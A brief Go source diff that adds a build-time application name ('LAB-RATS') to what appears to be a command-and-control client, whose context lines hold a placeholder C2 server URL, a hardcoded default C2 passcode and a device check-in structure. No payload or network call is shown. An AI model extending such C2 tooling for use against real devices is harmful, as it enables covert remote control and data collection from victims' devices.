@@ -31,6 +31,9 @@ var c2ServerURL = "https://your-c2-server.onrender.com"
 // Default C2 Passcode (Injected at build time via -ldflags="-X main.c2Passcode=...")
 var c2Passcode = "admin1337"
 
+// Default Application Name (Injected at build time via -ldflags="-X main.appName=...")
+var appName = "LAB-RATS"
+
 type DeviceCheckin struct {
 	DeviceID string `json:"deviceId"`
 	Brand    string `json:"brand"`
